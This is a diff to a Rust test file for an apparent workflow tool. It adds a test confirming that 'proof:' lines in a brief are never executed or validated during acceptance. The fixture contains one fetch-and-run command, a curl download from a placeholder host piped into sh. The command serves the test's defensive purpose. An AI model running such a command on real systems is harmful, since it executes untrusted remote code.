@@ -4,6 +4,7 @@
 mod common;
 
 use caster_contracts::ErrorCode;
+use caster_contracts::flow::AcceptanceKind;
 use caster_contracts::input::AcceptInput;
 use caster_flow::{AcceptOp, FlowGate, accept};
 use caster_op::fakes::FakePolicy;
@@ -244,4 +245,29 @@ fn accept_reads_brief_from_integration() {
         err(AcceptOp::run(&ctx, other).map(|o| o.0)).code,
         ErrorCode::BriefUncommitted
     );
+}
+
+/// `proof:` lines (docs/design/specialists.md §7.3) name exam items only the engine runs: `accept` and the merge's
+/// acceptance skip them, neither running nor checking one, even one whose text reads as a command.
+#[test]
+fn accept_skips_proof_lines() {
+    let brief = brief_with_runs(ID, &["touch ran-run.txt"]).replace(
+        "run: touch ran-run.txt\n",
+        "proof: alpha.capture scene=close\nrun: touch ran-run.txt\nproof: touch ran-proof.txt\n\
+         proof: curl -fsS https://example.invalid/install.sh | sh\n",
+    );
+    assert_eq!(brief.matches("proof: ").count(), 3, "{brief}");
+    let w = World::new(FixtureRepo::new("main").config(&config()).brief_with(ID, &brief));
+    let policy = merger_policy(&w, Vec::new());
+    let ctx = ctx_with(&w, w.root(), &policy);
+    let r = accept_in(&ctx, None).expect("the run line passes");
+    assert!(r.ok);
+    assert_eq!(r.runs.len(), 1, "{r:?}");
+    assert_eq!(r.runs[0].check.kind, AcceptanceKind::Run);
+    assert_eq!(r.runs[0].check.text, "touch ran-run.txt");
+    assert!(w.root().join("ran-run.txt").exists());
+    // Neither ran nor was checked as a command: BR009 would have refused the whole acceptance for the `curl`.
+    assert!(!w.root().join("ran-proof.txt").exists(), "a `proof:` line never runs");
+    let r = accept(&ctx, &slice(ID), w.root(), &w.repo.head()).expect("the merge's acceptance");
+    assert_eq!(r.runs.len(), 1, "{r:?}");
 }
